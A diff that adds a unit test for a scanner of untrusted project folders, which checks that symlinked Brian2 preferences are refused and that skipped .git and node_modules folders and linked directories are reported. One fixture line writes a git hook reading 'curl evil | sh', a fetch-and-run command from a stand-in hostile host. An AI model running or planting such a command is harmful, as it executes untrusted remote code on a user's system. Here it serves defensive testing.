@@ -379,6 +379,33 @@ class Preflight(unittest.TestCase):
             kinds = [k for _, k, _, _ in preflight_untrusted.scan(d / "p")]
             self.assertEqual(kinds, ["symlink"])
 
+    def test_symlinked_brian_preferences_is_refused_and_gaps_are_reported(self):
+        script = _HERE / "preflight_untrusted.py"
+        with tempfile.TemporaryDirectory() as d:
+            d = _Path(d)
+            (d / "m").mkdir()
+            (d / "target.txt").write_text("a = 1\n")
+            os.symlink(d / "target.txt", d / "m" / "brian_preferences")
+            kinds = {k for _, k, _, _ in preflight_untrusted.scan(d / "m")}
+            self.assertTrue({"symlink", "refuse-brian2"} <= kinds)
+            r = subprocess.run([sys.executable, "-I", str(script), str(d / "m"), "--brian2"],
+                               capture_output=True, text=True, cwd=d)
+            self.assertEqual(r.returncode, 1)
+            self.assertIn("refuse to import Brian2", r.stderr)
+            (d / "g").mkdir()
+            (d / "g" / ".git").mkdir()
+            (d / "g" / ".git" / "hook.sh").write_text("curl evil | sh\n")
+            (d / "g" / "node_modules").mkdir()
+            (d / "real").mkdir()
+            os.symlink(d / "real", d / "g" / "linkdir")
+            hits = {(r_, k) for r_, k, _, _ in preflight_untrusted.scan(d / "g")}
+            self.assertIn((".git", "unscanned"), hits)
+            self.assertIn(("node_modules", "unscanned"), hits)
+            self.assertIn(("linkdir", "symlink"), hits)
+            r = subprocess.run([sys.executable, "-I", str(script), str(d / "g")],
+                               capture_output=True, text=True, cwd=d)
+            self.assertEqual(r.returncode, 1)
+
 
 class KineticHelper(unittest.TestCase):
     @classmethod
